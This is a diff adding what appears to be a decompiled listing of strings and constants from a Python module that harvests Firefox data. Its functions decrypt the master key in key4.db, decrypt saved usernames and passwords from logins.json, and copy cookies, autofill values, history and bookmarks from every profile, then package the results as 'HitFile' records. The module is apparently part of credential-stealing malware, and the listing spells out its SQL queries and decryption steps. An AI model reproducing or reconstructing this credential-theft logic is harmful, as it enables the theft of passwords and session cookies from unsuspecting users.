@@ -1,0 +1,545 @@
+MODULE app.handlers.firefox
+===========================
+
+Names, texts and values used by each function, in machine code order.
+This is not source code. Branches and loops are not shown. Most logging calls are hidden.
+
+
+----------------------------------------------------------------------
+FUNCTION _parse_asn1_length   (address 0x94c70, 3164 bytes)
+Developer description: Parse ASN.1 length. Returns (length, header_size).
+
+  (0, 0)
+  128
+  127
+  (0, 1)
+  8
+  'length'
+  (0, 0)
+  'offset'
+  'length'
+
+----------------------------------------------------------------------
+FUNCTION _extract_octet_string_at   (address 0x958d0, 2729 bytes)
+Developer description: Extract OCTET STRING at exact offset. Returns (content, next_offset).
+
+  4
+  '_parse_asn1_length'
+  b''
+
+----------------------------------------------------------------------
+FUNCTION _extract_integer_at   (address 0x96380, 3976 bytes)
+Developer description: Extract INTEGER at exact offset. Returns (value, next_offset).
+
+  2
+  '_parse_asn1_length'
+  8
+  'value'
+
+----------------------------------------------------------------------
+FUNCTION _find_next_tag   (address 0x97310, 1295 bytes)
+Developer description: Find next occurrence of tag starting from offset.
+
+  'offset'
+
+----------------------------------------------------------------------
+FUNCTION _get_profiles   (address 0x97820, 2641 bytes)
+Developer description: Get all Firefox profile directories.
+
+  'FIREFOX_PROFILES_PATH'
+  'join'
+  'FIREFOX_PROFILES_PATH'
+
+----------------------------------------------------------------------
+FUNCTION _decrypt_pbes2   (address 0x98280, 11603 bytes)
+Developer description: Decrypt PBES2 encrypted data.
+
+  '_find_oid'
+  'OID_AES256_CBC'
+  '_find_oid'
+  'OID_PBKDF2'
+  '_find_next_tag'
+  4
+  '_extract_octet_string_at'
+  '_find_next_tag'
+  2
+  '_extract_integer_at'
+  '_find_oid'
+  'OID_AES256_CBC'
+  '_find_next_tag'
+  4
+  '_extract_octet_string_at'
+  b'\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00'
+  '_find_oid'
+  'OID_DES_EDE3_CBC'
+  '_find_next_tag'
+  4
+  '_extract_octet_string_at'
+  b'\x00\x00\x00\x00\x00\x00\x00\x00'
+  b'\x04\x0e'
+  b''
+  4
+  'ciphertext'
+  'idx'
+  '_extract_octet_string_at'
+  'idx'
+  '_find_next_tag'
+  'hashlib'
+  'sha1'
+  'digest'
+  24
+  32
+  'PBKDF2'
+  'SHA256'
+  ('dkLen', 'count', 'hmac_hash_module')
+  'iv'
+  slice(None, 16, None)
+  'ljust'
+  (16, b'\x00')
+  'AES'
+  'new'
+  'AES'
+  'MODE_CBC'
+  'iv'
+  slice(None, 8, None)
+  'ljust'
+  (8, b'\x00')
+  'DES3'
+  'new'
+  'DES3'
+  'MODE_CBC'
+  'decrypt'
+  'ciphertext'
+  16
+  'encrypted_blob'
+  'PBES2 decrypt failed'
+
+----------------------------------------------------------------------
+FUNCTION _extract_master_key   (address 0x9afe0, 8150 bytes)
+Developer description: Extract and decrypt the master key from key4.db.
+
+  'get_temp_copy'
+  'firefox.exe'
+  {'suffix': '.db'}
+  'Failed to copy key4.db'
+  'profile='
+  'sqlite3'
+  'connect'
+  'cursor'
+  ("SELECT item1 FROM metadata WHERE id = 'password'")
+  'execute'
+  'fetchone'
+  b''
+  ('SELECT a11 FROM nssPrivate WHERE a11 IS NOT NULL ORDER BY length(a11) DESC')
+  'execute'
+  'fetchone'
+  'close'
+  'No master key in nssPrivate'
+  'profile='
+  '_find_oid'
+  'OID_PBKDF2'
+  '_decrypt_pbes2'
+  b''
+  'Master key decryption failed'
+  'profile='
+  'Master key extracted'
+  'profile='
+  ' alg='
+  '3DES'
+  'AES-256'
+  ' key_len='
+  'DecryptionContext'
+  ('key', 'is_aes')
+  'key4.db extraction failed'
+  'profile='
+  ' error='
+  'unlink'
+
+----------------------------------------------------------------------
+FUNCTION _decrypt_login   (address 0x9cfc0, 9688 bytes)
+Developer description: Decrypt a single encrypted login field.
+
+  'key'
+  'base64'
+  'b64decode'
+  '_find_oid'
+  'OID_AES256_CBC'
+  '_find_oid'
+  'OID_AES256_CBC'
+  '_find_next_tag'
+  'OID_AES256_CBC'
+  4
+  '_extract_octet_string_at'
+  b'\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00'
+  '_find_oid'
+  'OID_DES_EDE3_CBC'
+  '_find_next_tag'
+  'OID_DES_EDE3_CBC'
+  4
+  '_extract_octet_string_at'
+  b'\x00\x00\x00\x00\x00\x00\x00\x00'
+  b''
+  4
+  'idx'
+  '_extract_octet_string_at'
+  'idx'
+  '_find_next_tag'
+  'ciphertext'
+  'key'
+  slice(None, 32, None)
+  'ljust'
+  (32, b'\x00')
+  slice(None, 16, None)
+  'ljust'
+  (16, b'\x00')
+  'AES'
+  'new'
+  'AES'
+  'MODE_CBC'
+  slice(None, 24, None)
+  'ljust'
+  (24, b'\x00')
+  slice(None, 8, None)
+  'ljust'
+  (8, b'\x00')
+  'DES3'
+  'new'
+  'DES3'
+  'MODE_CBC'
+  'decrypt'
+  'ciphertext'
+  16
+  'decode'
+  ('utf-8', 'ignore')
+  ('errors')
+  'rstrip'
+  ('\x00')
+  'Login decryption failed'
+
+----------------------------------------------------------------------
+FUNCTION _get_passwords_from_profile   (address 0x9f5a0, 8319 bytes)
+Developer description: Extract passwords from a single Firefox profile.
+
+  'join'
+  'logins.json'
+  'join'
+  'key4.db'
+  '_extract_master_key'
+  'utf-8'
+  'r'
+  'json'
+  'load'
+  'logins_data'
+  'get'
+  'logins'
+  'Login entries found'
+  'profile='
+  ' count='
+  'get'
+  ('hostname', '')
+  'get'
+  ('encryptedUsername', '')
+  'get'
+  ('encryptedPassword', '')
+  'url'
+  'N/A'
+  'username'
+  'N/A'
+  'password'
+  'Firefox'
+  'browser'
+  'profile'
+  '_decrypt_login'
+  'Failed to parse logins.json'
+  'profile='
+  ' error='
+
+----------------------------------------------------------------------
+FUNCTION _get_cookies_from_profile   (address 0xa1620, 9617 bytes)
+Developer description: Extract cookies from a single Firefox profile. Firefox cookies are NOT encrypted.
+
+  'join'
+  'cookies.sqlite'
+  'get_temp_copy'
+  'firefox.exe'
+  {'suffix': '.db'}
+  'Failed to copy cookies.sqlite'
+  'profile='
+  'sqlite3'
+  'connect'
+  'cursor'
+  ('SELECT host, name, value, path, expiry FROM moz_cookies')
+  'execute'
+  'fetchall'
+  'Cookie entries found'
+  'profile='
+  ' count='
+  bigint(11644473600)
+  1000000
+  'hostKey'
+  'name'
+  'value'
+  'path'
+  '/'
+  'expiresUtc'
+  'Firefox'
+  'browser'
+  'profile'
+  'close'
+  'Cookie extraction failed'
+  'profile='
+  ' error='
+  'unlink'
+
+----------------------------------------------------------------------
+FUNCTION get_firefox_passwords   (address 0xa3bc0, 6146 bytes)
+Developer description: Get passwords from all Firefox profiles.
+
+  ('f.pwd', 'start')
+  '_get_profiles'
+  ('f.pwd', 'noprof')
+  'No Firefox profiles'
+  'Firefox not installed'
+  'Starting Firefox password extraction'
+  'profiles='
+  '_get_passwords_from_profile'
+  'Passwords extracted'
+  'profile='
+  ' count='
+  '_get_passwords_from_profile'
+  'f.pwd'
+  'n'
+  'Firefox passwords complete'
+  'total='
+
+----------------------------------------------------------------------
+FUNCTION get_firefox_cookies   (address 0xa53d0, 6146 bytes)
+Developer description: Get cookies from all Firefox profiles.
+
+  ('f.cok', 'start')
+  '_get_profiles'
+  ('f.cok', 'noprof')
+  'No Firefox profiles'
+  'Firefox not installed'
+  'Starting Firefox cookie extraction'
+  'profiles='
+  '_get_cookies_from_profile'
+  'Cookies extracted'
+  'profile='
+  ' count='
+  '_get_cookies_from_profile'
+  'f.cok'
+  'n'
+  'Firefox cookies complete'
+  'total='
+
+----------------------------------------------------------------------
+FUNCTION _get_autofills_from_profile   (address 0xa6be0, 8311 bytes)
+
+  'join'
+  'formhistory.sqlite'
+  'tempfile'
+  'shutil'
+  'mktemp'
+  ('.db')
+  ('suffix')
+  'copy2'
+  'Failed to copy formhistory'
+  'profile='
+  ' error='
+  'sqlite3'
+  'connect'
+  'cursor'
+  ('SELECT fieldname, value FROM moz_formhistory')
+  'execute'
+  'fetchall'
+  'Autofill entries found'
+  'profile='
+  ' count='
+  'name'
+  'value'
+  'Firefox'
+  'browser'
+  'profile'
+  'close'
+  'Autofill extraction failed'
+  'profile='
+  ' error='
+  'unlink'
+
+----------------------------------------------------------------------
+FUNCTION get_firefox_autofills   (address 0xa8c60, 6146 bytes)
+Developer description: Get autofill entries from all Firefox profiles.
+
+  ('f.atf', 'start')
+  '_get_profiles'
+  ('f.atf', 'noprof')
+  'No Firefox profiles'
+  'Firefox not installed'
+  'Starting Firefox autofill extraction'
+  'profiles='
+  '_get_autofills_from_profile'
+  'Autofills extracted'
+  'profile='
+  ' count='
+  '_get_autofills_from_profile'
+  'f.atf'
+  'n'
+  'Firefox autofills complete'
+  'total='
+
+----------------------------------------------------------------------
+FUNCTION _format_firefox_time   (address 0xaa470, 1395 bytes)
+Developer description: Convert Firefox timestamp (microseconds since Unix epoch) to readable date.
+
+  'N/A'
+  ('datetime')
+  'datetime'
+  1000000
+  'fromtimestamp'
+  ('%Y-%m-%d %H:%M:%S')
+  'strftime'
+  'N/A'
+
+----------------------------------------------------------------------
+FUNCTION _get_history_from_profile_file   (address 0xaa9f0, 9459 bytes)
+
+  'join'
+  'places.sqlite'
+  'tempfile'
+  'shutil'
+  'mktemp'
+  ('.db')
+  ('suffix')
+  'copy2'
+  'Failed to copy places.sqlite'
+  'profile='
+  ' error='
+  'sqlite3'
+  'connect'
+  'cursor'
+  ('\n            SELECT url, title, visit_count, last_visit_date\n            FROM moz_places\n            WHERE visit_count > 0\n            ORDER BY last_visit_date DESC\n            LIMIT 5000\n        ')
+  'execute'
+  'fetchall'
+  'close'
+  '# Firefox | '
+  ' | '
+  ' entries'
+  slice(None, 150, None)
+  '...'
+  '-'
+  slice(None, 500, None)
+  '...'
+  ' | '
+  'x | '
+  ' | '
+  'close'
+  'lines'
+  '_format_firefox_time'
+  'unlink'
+  'lines'
+  '\n'
+  'History extraction failed'
+  'profile='
+  ' error='
+  'unlink'
+
+----------------------------------------------------------------------
+FUNCTION _get_bookmarks_from_profile_file   (address 0xacef0, 12855 bytes)
+
+  'join'
+  'places.sqlite'
+  'tempfile'
+  'shutil'
+  'mktemp'
+  ('.db')
+  ('suffix')
+  'copy2'
+  'Failed to copy places.sqlite'
+  'profile='
+  ' error='
+  'sqlite3'
+  'connect'
+  'cursor'
+  ('SELECT id, title FROM moz_bookmarks WHERE type = 2')
+  'execute'
+  'fetchall'
+  'Unnamed'
+  ("\n            SELECT b.title, p.url, b.parent\n            FROM moz_bookmarks b\n            JOIN moz_places p ON b.fk = p.id\n            WHERE b.type = 1 AND p.url NOT LIKE 'place:%'\n        ")
+  'execute'
+  'fetchall'
+  'close'
+  'get'
+  'Other'
+  'append'
+  'name'
+  '(No title)'
+  'url'
+  'close'
+  'bookmarks_by_folder'
+  'unlink'
+  'bookmarks_by_folder'
+  'Browser: Firefox'
+  'Profile: '
+  '_get_bookmarks_from_profile_file.<locals>.<genexpr>'
+  '<genexpr>'
+  'Total Bookmarks: '
+  '================================================================================'
+  'sorted'
+  '['
+  ']'
+  '  '
+  'name'
+  'append'
+  '    '
+  'url'
+  'lines'
+  '\n'
+  'Bookmarks extraction failed'
+  'profile='
+  ' error='
+  'unlink'
+
+----------------------------------------------------------------------
+FUNCTION get_firefox_files   (address 0xb06f0, 9874 bytes)
+Developer description: Get history and bookmarks files from all Firefox profiles.
+
+  ('HitFile', 'HitFileCategory')
+  'files'
+  'HitFile'
+  'HitFileCategory'
+  ('ff0', 'start')
+  '_get_profiles'
+  ('ff0', 'noprof')
+  'Starting Firefox files extraction'
+  'profiles='
+  'replace'
+  (' ', '_')
+  '_get_history_from_profile_file'
+  'Firefox_'
+  '_History.txt'
+  'BROWSER'
+  'encode'
+  ('utf-8')
+  ('data')
+  'History file created'
+  'profile='
+  '_get_bookmarks_from_profile_file'
+  'Firefox_'
+  '_Bookmarks.txt'
+  'append'
+  'BROWSER'
+  'encode'
+  ('utf-8')
+  ('data')
+  'Bookmarks file created'
+  'profile='
+  '_get_history_from_profile_file'
+  'files'
+  '_get_bookmarks_from_profile_file'
+  'files'
+  'ff9'
+  'n'
+  'files'
+  'Firefox files extraction complete'
+  'files='
